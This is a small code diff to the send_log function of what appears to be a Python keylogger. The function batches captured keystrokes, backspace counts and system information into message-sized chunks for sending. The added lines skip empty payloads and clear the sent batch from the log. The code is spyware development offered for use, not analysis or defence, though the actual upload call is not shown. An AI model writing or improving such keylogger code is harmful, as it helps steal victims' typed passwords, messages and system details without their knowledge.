@@ -66,6 +66,14 @@ def send_log():
                 log_content += f"\n__**[Key.backspace]**__ (kliknięto {current_backspaces} razy)"
             system_info = get_system_info() if not system_info_sent else ""
             full_payload_text = f"{system_info}\n\n{log_content}"
+
+            if not full_payload_text.strip():
+                with log_lock:
+                    del key_log[:batch_len]
+                    if backspace_count == current_backspaces:
+                        backspace_count = 0
+                continue
+            
             chunks = [
                 full_payload_text[i:i + MAX_MESSAGE_LENGTH]
                 for i in range(0, len(full_payload_text), MAX_MESSAGE_LENGTH)
